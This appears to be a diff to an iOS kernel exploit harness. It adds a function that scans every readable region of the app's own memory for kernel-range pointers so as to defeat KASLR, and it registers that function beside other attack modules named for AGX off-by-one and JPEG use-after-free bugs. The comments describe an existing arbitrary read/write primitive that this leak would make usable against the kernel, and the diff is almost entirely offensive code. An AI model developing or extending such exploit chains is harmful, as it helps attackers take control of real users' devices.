@@ -4401,6 +4401,66 @@ NSString *ModAGXOffByOne(void) {
     return out;
 }
 
+// ---- full address-space scan for kernel pointers ---------------------------
+// The chain is blocked on one thing: no kernel pointer is reachable in the
+// app's address space, so the proven arbitrary read/write has nothing to aim
+// at and KASLR cannot be defeated.  The earlier scan reported zero, but it
+// looked for one narrow pattern.
+//
+// This walks EVERY mapped region of our own task with mach_vm_region and scans
+// each for any 8-byte value in any kernel range:
+//     0xfffffff0xxxxxxxx   kernel heap / kalloc
+//     0xfffffe00xxxxxxxx   kernel text (arm64e with the high base)
+//     0xffffff80xxxxxxxx   the classic arm64 kernel base range
+// A single hit gives the KASLR slide and turns the arbitrary R/W into a
+// kernel-capable primitive, so this is the highest-value measurement left.
+NSString *ModKptrScan(void) {
+    NSMutableString *out = [NSMutableString string];
+    mach_vm_address_t addr = 0;
+    int regions = 0, readable = 0;
+    long long hits = 0;
+    NSMutableString *examples = [NSMutableString string];
+
+    while (1) {
+        mach_vm_size_t sz = 0;
+        mach_port_t obj = 0;
+        vm_region_basic_info_data_t info;
+        mach_msg_type_number_t cnt = VM_REGION_BASIC_INFO_COUNT_64;
+        kern_return_t kr = mach_vm_region(mach_task_self(), &addr, &sz,
+                                          VM_REGION_BASIC_INFO_64,
+                                          (vm_region_info_t)&info, &cnt, &obj);
+        if (kr != KERN_SUCCESS) break;
+        regions++;
+        if (info.protection & VM_PROT_READ) {
+            readable++;
+            // scan in 8-byte steps; skip the region if it is not readable
+            uint64_t *p = (uint64_t *)addr;
+            size_t n = sz / 8;
+            for (size_t i = 0; i < n; i++) {
+                uint64_t v = p[i];
+                uint32_t hi = (uint32_t)(v >> 32);
+                if (hi == 0xfffffff0 || hi == 0xfffffe00 ||
+                    hi == 0xffffff80 || hi == 0xffffffff) {
+                    hits++;
+                    if (hits <= 20)
+                        [examples appendFormat:@"  %#llx = %#llx\n",
+                            (unsigned long long)(addr + i * 8),
+                            (unsigned long long)v];
+                }
+            }
+        }
+        addr += sz;
+        if (addr == 0) break;
+        if (regions > 20000) break;          // safety bound
+    }
+
+    [out appendFormat:@"regions walked: %d (%d readable)\n", regions, readable];
+    [out appendFormat:@"kernel-range values found: %lld\n", hits];
+    if (hits) [out appendString:examples];
+    [out appendString:@"kptr scan done\n"];
+    return out;
+}
+
 NSString *ModIOTimeSyncReach(void) {
     CFMutableDictionaryRef m = IOServiceMatching("IOTimeSyncClockManager");
     io_service_t d = m ? IOServiceGetMatchingService(kIOMainPortDefault, m) : 0;   /* consumes m */
@@ -4469,6 +4529,7 @@ NSString *RunKernelPath(NSString *name) {
     if ([name hasPrefix:@"agx sel4"])           return ModAGXSel4();
     if ([name hasPrefix:@"agx boundary"])       return ModAGXBoundary();
     if ([name hasPrefix:@"agx offbyone"])       return ModAGXOffByOne();
+    if ([name hasPrefix:@"kptr scan"])         return ModKptrScan();
     if ([name hasPrefix:@"jpeg uaf"])           return ModJPEGUAF();
     if ([name hasPrefix:@"jpeg sync"])          return ModJPEGSyncProbe();
     if ([name hasPrefix:@"jpeg stall"])         return ModJPEGStallHunt();
